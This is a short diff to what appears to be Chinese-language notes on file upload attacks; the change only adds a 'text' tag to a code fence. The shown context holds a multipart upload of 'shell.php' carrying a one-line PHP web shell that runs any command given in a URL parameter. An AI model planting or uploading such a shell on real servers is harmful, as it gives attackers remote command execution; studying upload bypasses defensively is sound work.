@@ -4,7 +4,7 @@
 
 ### 1. 基础上穿
 
-```
+```text
 1. 上传.php文件
    Content-Disposition: form-data; name="file"; filename="shell.php"
    <?php system($_GET['cmd']); ?>
